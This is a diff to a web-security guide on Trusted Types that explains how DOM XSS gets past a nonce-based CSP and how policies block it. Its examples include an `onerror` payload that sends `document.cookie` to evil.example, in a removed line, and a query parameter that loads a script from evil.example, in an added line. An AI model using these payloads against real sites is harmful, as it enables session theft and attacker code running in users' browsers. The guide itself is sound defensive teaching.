@@ -7,7 +7,7 @@ status: recommended
 order: 95
 appliesTo: [all]
 relatedSlugs: [content-security-policy, subresource-integrity, reporting-endpoints, x-xss-protection, sanitizer-api]
-updated: "2026-06-23T10:00:00.000Z"
+updated: "2026-12-30T00:00:00.000Z"
 sources:
   - title: "Trusted Types (W3C Working Draft)"
     url: "https://www.w3.org/TR/trusted-types/"
@@ -35,34 +35,41 @@ It reached [Baseline](https://web.dev/baseline) in February 2026 — Chrome and 
 
 ## Why it matters
 
-A nonce-based [CSP](/spec/security/content-security-policy/) stops an attacker injecting or running a new external script, but DOM XSS needs no new script element: it abuses code already on the page that writes untrusted input into a sink. Take a search widget that echoes the query from the URL:
+A nonce-based [CSP](/spec/security/content-security-policy/) already stops the best-known DOM XSS payload. Write `<img src=x onerror="…">` into `innerHTML` and the browser refuses to run the handler, because an inline event handler cannot carry a nonce. What a nonce does not stop is your own trusted code acting on an attacker's string. Take a loader that picks a widget from the URL:
 
 ```js
-// Vulnerable: q comes straight from the address bar
-const q = new URLSearchParams(location.search).get("q");
-results.innerHTML = `<h2>Results for ${q}</h2>`;
+// Vulnerable: the script address comes straight from the address bar
+const src = new URLSearchParams(location.search).get("widget");
+const script = document.createElement("script");
+script.src = src;
+document.head.append(script);
 ```
 
-A visitor sent to `?q=<img src=x onerror="fetch('https://evil.example/?c='+document.cookie)">` runs the attacker's script in your origin — the `onerror` handler fires the moment the broken image loads, and the session cookie leaves the building. No external script, no CSP `script-src` violation; a nonce never gets a look-in.
+A visitor sent to `?widget=https://evil.example/x.js` runs the attacker's script in your origin. Under a strict CSP with `'strict-dynamic'` there is no violation at all: that keyword passes trust on to any script a trusted script creates, and this one was created by yours.
 
-Trusted Types closes that gap. With `require-trusted-types-for 'script'` enforced, that `innerHTML` assignment throws a `TypeError` before the string ever reaches the parser, because `q` is a plain string and not a `TrustedHTML` value. To make the page work again you must route the value through a policy that sanitises it:
+Trusted Types closes that gap. With `require-trusted-types-for 'script'` enforced, the assignment to `script.src` throws a `TypeError`, because `src` is a plain string and not a `TrustedScriptURL`. To make the page work again you must route the value through a policy that checks it:
 
 ```js
 const policy = trustedTypes.createPolicy("escape", {
   createHTML: (s) => DOMPurify.sanitize(s),
+  createScriptURL: (s) => {
+    const url = new URL(s, location.origin);
+    if (url.origin !== location.origin) throw new TypeError("Script origin not allowed");
+    return url.href;
+  },
 });
-results.innerHTML = policy.createHTML(`<h2>Results for ${q}</h2>`);
+script.src = policy.createScriptURL(src);
 ```
 
-The `<img onerror>` is now stripped before it lands. The win is structural: the question stops being "did every developer remember to sanitise every sink?" and becomes "does *any* sink receive an unsanitised string?" — and the browser answers that for you, everywhere, by throwing.
+The HTML sinks deserve the same treatment. Injected markup does harm without running script, by planting a fake sign-in form for example, and on a site whose CSP still allows `'unsafe-inline'` the `onerror` payload runs. The win is structural: the question stops being "did every developer remember to sanitise every sink?" and becomes "does *any* sink receive an unsanitised string?" — and the browser answers that for you, everywhere, by throwing.
 
-This covers more than `innerHTML`. The three trusted types guard the three families of script-execution sink:
+The three trusted types guard the three families of script-execution sink:
 
 - **`TrustedHTML`** — markup parsers: `innerHTML`, `outerHTML`, `document.write()`, `insertAdjacentHTML()`, `<iframe srcdoc>`.
-- **`TrustedScript`** — direct code execution: `eval()`, `new Function()`, inline event-handler properties, a `<script>` element's text.
-- **`TrustedScriptURL`** — loading code by URL: `<script src>`, `Worker()`, `import()`.
+- **`TrustedScript`** — direct code execution: `eval()`, `new Function()`, event-handler attributes set from script (`setAttribute("onclick", …)`), a `<script>` element's text. Assigning a function to `element.onclick` is unaffected.
+- **`TrustedScriptURL`** — loading code by URL: `<script src>`, `Worker()`, `importScripts()`.
 
-Each turns "exploitable" into "throws before it executes".
+Each turns "exploitable" into "throws before it executes". Dynamic `import()` is a gap: the specification defines no check for it, and Chrome 159 loads a module from a plain string even with enforcement on. Never build its address from untrusted input.
 
 ## How to implement
 
@@ -94,4 +101,4 @@ Each turns "exploitable" into "throws before it executes".
 
 - `curl -sI https://example.com | grep -i content-security-policy` should show `require-trusted-types-for 'script'`.
 - In DevTools, run `document.body.innerHTML = '<img src=x>'`; under enforcement it throws a `TypeError`.
-- Wire violations to a [reporting endpoint](/spec/security/reporting-endpoints/) and watch for `trusted-types-sink-violation` reports before and after you tighten.
+- Wire violations to a [reporting endpoint](/spec/security/reporting-endpoints/) and watch for `csp-violation` reports whose `effectiveDirective` is `require-trusted-types-for` (blocked URL `trusted-types-sink`) or `trusted-types` (`trusted-types-policy`).
